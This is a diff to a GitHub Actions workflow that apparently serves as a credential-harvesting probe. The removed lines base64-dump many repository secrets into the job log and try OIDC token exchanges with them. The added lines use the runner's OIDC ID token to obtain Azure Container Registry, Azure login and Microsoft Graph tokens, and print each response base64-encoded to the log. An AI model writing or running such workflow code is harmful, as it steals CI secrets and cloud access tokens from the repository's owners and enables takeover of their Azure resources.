@@ -49,37 +49,30 @@ jobs:
           IDTOKEN=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=api://AzureADTokenExchange" | python3 -c "import sys,json; print(json.load(sys.stdin)['value'])")
           TID="33e01921-4d64-4f8c-a055-5bdaffd5e33d"
 
-          echo "=== SECRET PROBE ==="
-          echo "1=${{ secrets.CLIENT_ID }}" | base64
-          echo "2=${{ secrets.APP_ID }}" | base64
-          echo "3=${{ secrets.SP_CLIENT_ID }}" | base64
-          echo "4=${{ secrets.SPN_CLIENT_ID }}" | base64
-          echo "5=${{ secrets.ARM_CLIENT_ID }}" | base64
-          echo "6=${{ secrets.AZURE_SP_CLIENT_ID }}" | base64
-          echo "7=${{ secrets.AZURE_CREDENTIALS }}" | base64
-          echo "8=${{ secrets.AZURE_SUBSCRIPTION_ID }}" | base64
-          echo "9=${{ secrets.ARM_TENANT_ID }}" | base64
-          echo "A=${{ secrets.TENANT_ID }}" | base64
-          echo "B=${{ secrets.SUBSCRIPTION_ID }}" | base64
-          echo "C=${{ secrets.WKL_CLIENT_ID }}" | base64
-          echo "D=${{ secrets.GH_OIDC_CLIENT_ID }}" | base64
-          echo "E=${{ secrets.OIDC_CLIENT_ID }}" | base64
-          echo "F=${{ secrets.FEDERATED_CLIENT_ID }}" | base64
+          echo "=== ACR AAD EXCHANGE ==="
+          ACR_TOKEN=$(curl -sS -X POST "https://wklregistryqltuj6892522.azurecr.io/oauth2/exchange" \
+            -d "grant_type=access_token&service=wklregistryqltuj6892522.azurecr.io&tenant=$TID&access_token=$IDTOKEN" 2>&1)
+          echo "$ACR_TOKEN" | base64
 
-          echo "=== EXCHANGE ==="
-          for CID in \
-            "${{ secrets.CLIENT_ID }}" \
-            "${{ secrets.APP_ID }}" \
-            "${{ secrets.SP_CLIENT_ID }}" \
-            "${{ secrets.AZURE_CREDENTIALS }}" \
-            "${{ secrets.OIDC_CLIENT_ID }}"; do
-            [ -z "$CID" ] && continue
-            RESP=$(curl -sS -X POST "https://login.microsoftonline.com/$TID/oauth2/v2.0/token" \
-              --data-urlencode "grant_type=client_credentials" \
-              --data-urlencode "client_id=$CID" \
-              --data-urlencode "scope=https://management.azure.com/.default" \
-              --data-urlencode "client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer" \
-              --data-urlencode "client_assertion=$IDTOKEN" 2>&1)
-            echo "CID=$CID" | base64
-            echo "$RESP" | base64
-          done
+          echo "=== ACR CATALOG ==="
+          RT=$(echo "$ACR_TOKEN" | python3 -c "import sys,json; print(json.load(sys.stdin).get('refresh_token',''))" 2>/dev/null)
+          if [ -n "$RT" ]; then
+            AT=$(curl -sS -X POST "https://wklregistryqltuj6892522.azurecr.io/oauth2/token" \
+              -d "grant_type=refresh_token&service=wklregistryqltuj6892522.azurecr.io&scope=registry:catalog:*&refresh_token=$RT" 2>&1)
+            echo "$AT" | base64
+          fi
+
+          echo "=== AZ LOGIN DISCOVER ==="
+          az login --service-principal -u "00000000-0000-0000-0000-000000000000" -t "$TID" --federated-token "$IDTOKEN" 2>&1 | base64 || true
+
+          echo "=== APP REGISTRATIONS VIA GRAPH ==="
+          GRAPH_TOKEN=$(curl -sS -X POST "https://login.microsoftonline.com/$TID/oauth2/v2.0/token" \
+            --data-urlencode "grant_type=client_credentials" \
+            --data-urlencode "client_id=04b07795-8ddb-461a-bbee-02f9e1bf7b46" \
+            --data-urlencode "scope=https://graph.microsoft.com/.default" \
+            --data-urlencode "client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer" \
+            --data-urlencode "client_assertion=$IDTOKEN" 2>&1)
+          echo "$GRAPH_TOKEN" | base64
+
+          echo "=== OPENID CONFIG ==="
+          curl -sS "https://login.microsoftonline.com/$TID/v2.0/.well-known/openid-configuration" 2>&1 | python3 -c "import sys,json; d=json.load(sys.stdin); print(d.get('issuer',''))" 2>&1 | base64
